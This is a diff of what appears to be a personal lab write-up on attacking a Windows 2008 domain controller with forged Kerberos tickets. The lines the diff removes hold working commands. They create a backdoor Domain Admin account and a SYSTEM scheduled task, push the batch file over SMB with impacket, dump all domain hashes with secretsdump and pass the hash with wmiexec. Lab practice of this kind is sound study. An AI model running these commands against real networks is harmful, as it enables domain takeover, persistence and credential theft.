@@ -292,6 +292,9 @@ What did not work:
    * `dir \\ws08-dc.ws08.local\c$`
 7. `net use Z: \\ws08-dc.ws08.local\c$` --> "specified network password is not correct"
 
+I FIGURED IT OUT!!<br>
+
+
 ## Silver Ticket
 Get DC current time
 ```
@@ -361,36 +364,7 @@ schtasks /query /s ws08-dc /tn "WindowsUpdateCheck"
 <img width="854" height="203" alt="{F8206905-E7C9-48BB-9D43-E579927F1D51}" src="https://github.com/user-attachments/assets/0f448856-43b9-4a8f-904d-3a68e1c328f8" /><br>
 
 9d. Staging payloads over the forged SMB channel<br>
-On Kali:
-```
-# write a small action batch locally (threat-actor checklist: account + escalation + task + proof)
-cat > /tmp/actor.bat <<'EOF'
-@echo off
-set OUT=C:\ws08-out.txt
-echo === create a persistent backdoor account === > %OUT%
-net user ws08backdoor V1g!lance2026 /add /domain >> %OUT% 2>&1
-echo === escalate it to Domain Admins === >> %OUT%
-net group "Domain Admins" ws08backdoor /add /domain >> %OUT% 2>&1
-echo === verify Domain Admin membership === >> %OUT%
-net group "Domain Admins" /domain >> %OUT% 2>&1
-echo === persistence: scheduled task on the DC (SYSTEM) === >> %OUT%
-schtasks /create /tn WindowsUpdateCheck /tr "cmd /c echo ws08-backdoor >> C:\Windows\Temp\ws08.txt" /sc ONSTART /ru SYSTEM /f >> %OUT% 2>&1
-schtasks /query /tn WindowsUpdateCheck /fo LIST >> %OUT% 2>&1
-echo === done === >> %OUT%
-EOF
-
-# push it onto the DC's C:\ over the forged ticket
-printf 'use c$\nput /tmp/actor.bat\nexit\n' | impacket-smbclient -k -no-pass ws08-dc.ws08.local
-```
-
-
-9e. DCSync derived actions
-```
-# the WHOLE directory (all user + machine hashes):
-impacket-secretsdump 'ws08.local/svc_backup:trustno1!@192.168.77.53' > dump-all.txt
-# pass-the-hash with the DA hash (no Kerberos at all):
-impacket-wmiexec -hashes :8d7d16aaca4ce189e04f3155e704fafe 'ws08.local/svc_backup@ws08-dc.ws08.local'
-```
+**Cannot proceed with golden ticket not working. Might try golden ticket again later.**
 
 
 
